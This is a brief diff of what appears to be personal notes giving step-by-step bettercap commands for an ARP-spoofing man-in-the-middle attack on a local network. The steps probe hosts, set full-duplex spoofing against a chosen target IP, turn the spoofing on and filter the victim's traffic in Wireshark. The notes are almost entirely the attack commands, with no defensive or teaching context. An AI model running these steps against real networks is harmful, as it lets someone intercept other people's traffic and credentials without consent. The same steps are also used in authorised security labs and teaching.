@@ -1,11 +1,12 @@
-Net.probe on
+sudo bettercap -iface eth0
+
+net.probe on
 net.show
-Set arp.spoof.fullduplex true
-Set arp.spoof.targets (IP from netshow)
+set arp.spoof.fullduplex true
+set arp.spoof.targets (IP Target from net show)
 
-Open Wireshark
-Open wlan0
-Type in search
-ip.src == (ip address from net show)
+Open wireshark
+ip.src == (Target IP same as arp spoof)
 
-Arp.spoof on
+
+arp.spoof on
